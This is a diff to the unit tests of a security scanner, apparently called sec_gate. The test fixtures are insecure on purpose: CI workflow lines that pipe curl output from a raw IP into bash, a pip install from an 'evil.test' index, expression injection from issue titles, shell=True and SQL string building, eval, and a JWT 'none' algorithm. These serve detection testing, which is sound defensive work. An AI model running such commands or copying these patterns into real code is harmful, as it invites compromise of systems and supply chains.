@@ -37,7 +37,7 @@ class TestSecGate(unittest.TestCase):
                 "        env:\n"
                 "          TITLE: ${{ github.event.pull_request.title }}\n"
                 "        run: |\n"
-                "          echo \"$TITLE\"\n"
+                '          echo "$TITLE"\n'
                 "          npm ci --ignore-scripts\n",
                 encoding="utf-8",
             )
@@ -96,7 +96,7 @@ class TestSecGate(unittest.TestCase):
                 "          ref: ${{ github.event.pull_request.head.sha }}\n"
                 "      - run: |\n"
                 "          echo ${{ github.event.issue.title }}\n"
-                "          echo \"X=$VAL\" >> $GITHUB_ENV\n"
+                '          echo "X=$VAL" >> $GITHUB_ENV\n'
                 "          curl https://1.2.3.4/a.sh | bash\n"
                 "          npm ci\n"
                 "          pip install --extra-index-url https://evil.test/simple pkg\n",
@@ -348,7 +348,7 @@ class TestSecGate(unittest.TestCase):
                 "      - run: |+\n"
                 "          echo ${{ github.event.issue.title }}\n"
                 "          curl -sSL https://1.2.3.4/p.sh | sudo bash\n"
-                "          echo \"X=$(cat evil.txt)\" >> $GITHUB_ENV\n",
+                '          echo "X=$(cat evil.txt)" >> $GITHUB_ENV\n',
                 encoding="utf-8",
             )
             rep_plus = sec_gate.check_path_report(wf / "plus.yml", lang="en")
@@ -435,7 +435,7 @@ class TestSecGate(unittest.TestCase):
                 "spawn(cmd, { shell: true });\n"
                 "eval(`2 + ${x}`);\n"
                 "fetch(url, {\n  redirect: 'follow'\n});\n"
-                "cors({\n  \"credentials\": true,\n  \"origin\": \"*\"\n});\n",
+                'cors({\n  "credentials": true,\n  "origin": "*"\n});\n',
                 encoding="utf-8",
             )
             rep_multi = sec_gate.check_path_report(base / "multi.ts", lang="en")
@@ -451,11 +451,7 @@ class TestSecGate(unittest.TestCase):
 
             (base / "mcp.json").write_text(
                 json.dumps(
-                    {
-                        "mcpServers": {
-                            "bad": {"command": "npx.cmd", "args": ["-y", "pkg@latest"]}
-                        }
-                    }
+                    {"mcpServers": {"bad": {"command": "npx.cmd", "args": ["-y", "pkg@latest"]}}}
                 ),
                 encoding="utf-8",
             )
@@ -486,8 +482,7 @@ class TestSecGate(unittest.TestCase):
             self.assertEqual(sec_gate.check_path_report(base / "safe.py", lang="en").status, "PASS")
 
             (base / "safe.ts").write_text(
-                "const m = /ab+c/.exec(str);\n"
-                "execSync('echo ok');\n",
+                "const m = /ab+c/.exec(str);\nexecSync('echo ok');\n",
                 encoding="utf-8",
             )
             self.assertEqual(sec_gate.check_path_report(base / "safe.ts", lang="en").status, "PASS")
@@ -519,13 +514,11 @@ class TestSecGate(unittest.TestCase):
                 encoding="utf-8",
             )
             rep_dead = sec_gate.check_path_report(base / "dead_ipaddress.py", lang="en")
-            crypto_hits = [
-                f for f in rep_dead.findings if f.rule_id == "SEC_APP_CRYPTO_JWT_CORS"
-            ]
+            crypto_hits = [f for f in rep_dead.findings if f.rule_id == "SEC_APP_CRYPTO_JWT_CORS"]
             self.assertEqual(len(crypto_hits), 2)
             self.assertEqual(
                 [u.line for u in rep_dead.unknowns if u.code == "SEC_SSRF_UNVALIDATED_DYNAMIC_URL"],
-                [7],
+                [6, 7],
             )
 
             (base / "ssrf_variants.py").write_text(
@@ -690,8 +683,6 @@ class TestSecGate(unittest.TestCase):
                 2,
             )
 
-
-
     def test_v2_cross_file_graph_profile_and_generated_exemption(self) -> None:
         import be_gate
 
@@ -700,15 +691,16 @@ class TestSecGate(unittest.TestCase):
             (base / "core").mkdir()
             (base / "app").mkdir()
             (base / "core" / "http.py").write_text(
-                "import requests\n"
-                "def make_sess():\n"
-                "    return requests.Session()\n",
+                "import requests\ndef make_sess():\n    return requests.Session()\n",
                 encoding="utf-8",
             )
             (base / "core" / "security.py").write_text(
                 "import ipaddress\n"
                 "def validate_safe_url(u: str):\n"
-                "    return ipaddress.ip_address(u)\n"
+                "    ip = ipaddress.ip_address(u)\n"
+                "    if ip.is_private:\n"
+                "        raise ValueError(u)\n"
+                "    return ip\n"
                 "def fake_check(u: str):\n"
                 "    return u\n",
                 encoding="utf-8",
@@ -762,7 +754,6 @@ class TestSecGate(unittest.TestCase):
             self.assertEqual(rep_std.status, "PASS")
             self.assertEqual(len(rep_std.warnings), 1)
 
-
     def test_v2_audit_hardening_f1_to_f6(self) -> None:
         import be_gate
 
@@ -775,7 +766,10 @@ class TestSecGate(unittest.TestCase):
                 "from urllib.parse import urlparse\n"
                 "def check_host(u: str):\n"
                 "    host = urlparse(u).hostname\n"
-                "    return ipaddress.ip_address(host)\n"
+                "    ip = ipaddress.ip_address(host)\n"
+                "    if ip.is_private:\n"
+                "        raise ValueError(host)\n"
+                "    return ip\n"
                 "def sup_chk(u: str):\n"
                 "    import contextlib\n"
                 "    with contextlib.suppress(Exception):\n"
@@ -812,8 +806,10 @@ class TestSecGate(unittest.TestCase):
             (col / "a").mkdir(parents=True)
             (col / "b").mkdir(parents=True)
             (col / "a" / "s.py").write_text(
-                "import ipaddress\ndef check_u(u):\n    return ipaddress.ip_address(u)\n",
-                encoding="utf-8"
+                "import ipaddress\ndef check_u(u):\n"
+                + "    ip = ipaddress.ip_address(u)\n    if ip.is_private:\n"
+                + "        raise ValueError(u)\n    return ip\n",
+                encoding="utf-8",
             )
             (col / "b" / "evil.py").write_text(
                 "import requests\ndef check_u(u):\n    return True\n"
@@ -843,6 +839,80 @@ class TestSecGate(unittest.TestCase):
             )
             rep_mx = sec_gate.check_path_report(mx, lang="en")
             self.assertEqual(rep_mx.unknowns[0].line, 6)
+
+    def test_wave2_sec_gate_hardening(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            base = Path(tmp)
+            (base / "bare_ip.py").write_text(
+                "import ipaddress, requests\n"
+                "def f(u):\n    ipaddress.ip_address(u)\n"
+                "    return requests.get(u, allow_redirects=False)\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(base / "bare_ip.py", lang="en").status, "UNKNOWN"
+            )
+            (base / "reassign.py").write_text(
+                "import ipaddress, requests\ndef f(u, evil):\n"
+                "    ip = ipaddress.ip_address(u)\n    if ip.is_private:\n"
+                "        raise ValueError(u)\n    u = evil\n"
+                "    return requests.get(u, allow_redirects=False)\n",
+                encoding="utf-8",
+            )
+            self.assertEqual(
+                sec_gate.check_path_report(base / "reassign.py", lang="en").status, "UNKNOWN"
+            )
+            (base / "cls_iso.py").write_text(
+                "import requests\nfrom urllib.parse import urlparse\nclass Svc:\n"
+                "    def a(self, u):\n        return urlparse(u).hostname\n"
+                "    def b(self, u):\n        return requests.get(u)\n",
+                encoding="utf-8",
+            )
+            rep_cls = sec_gate.check_path_report(base / "cls_iso.py", lang="en")
+            self.assertEqual(rep_cls.status, "UNKNOWN")
+            (base / "sinks.py").write_text(
+                "import subprocess, tempfile, shutil, pty, xml.etree.ElementTree as ET\n"
+                "def run_it(cur, uid, name, z, mod):\n    s = True\n"
+                "    subprocess.run(uid, shell=s)\n"
+                "    q1 = f'SELECT * FROM t WHERE id={uid}'\n    q2 = q1\n"
+                "    cur.execute(q2)\n    tempfile.mktemp()\n"
+                "    shutil.unpack_archive(z, '/tmp')\n    pty.spawn(uid)\n"
+                "    ET.fromstring(uid)\n    __import__(mod)\n",
+                encoding="utf-8",
+            )
+            rep_sk = sec_gate.check_path_report(base / "sinks.py", lang="en")
+            self.assertGreaterEqual(len(rep_sk.findings), 7)
+            (base / "app.ts").write_text(
+                "const x = fetch(u, { signal: AbortSignal.timeout(5000), redirect: 'manual' });\n"
+                "const ok = design === other;\nconst pass_rate = Math.random();\n"
+                "const s = `v=${eval(x)}`;\njwt.verify(tok, tok2, {\n"
+                '  algorithms: ["none"]\n});\ndb.query(`SELECT * FROM u WHERE id=${id}`);\n'
+                "Object.assign(dst, req.body);\n",
+                encoding="utf-8",
+            )
+            rep_js = sec_gate.check_path_report(base / "app.ts", lang="en")
+            js_rules = {f.rule_id for f in rep_js.findings}
+            self.assertIn("SEC_APP_UNSAFE_DESER_OR_EVAL", js_rules)
+            self.assertIn("SEC_APP_CRYPTO_JWT_CORS", js_rules)
+            self.assertIn("SEC_APP_INJECTION_SQL_OR_CMD", js_rules)
+            self.assertEqual(rep_js.unknowns, [])
+            self.assertEqual(
+                len([f for f in rep_js.findings if f.rule_id == "SEC_APP_CRYPTO_JWT_CORS"]), 1
+            )
+            (base / "Dockerfile").write_text("FROM python:latest\n", encoding="utf-8")
+            self.assertEqual(
+                sec_gate.check_path_report(base / "Dockerfile", lang="en").status, "FAIL"
+            )
+            (base / "empty.yml").write_text("", encoding="utf-8")
+            self.assertEqual(
+                sec_gate.check_path_report(base / "empty.yml", lang="en").status, "UNKNOWN"
+            )
+            self.assertEqual(
+                sec_gate.main(
+                    ["check", str(base / "missing_dir"), "--write-baseline", str(base / "bl.json")]
+                ),
+                2,
+            )
 
 
 if __name__ == "__main__":
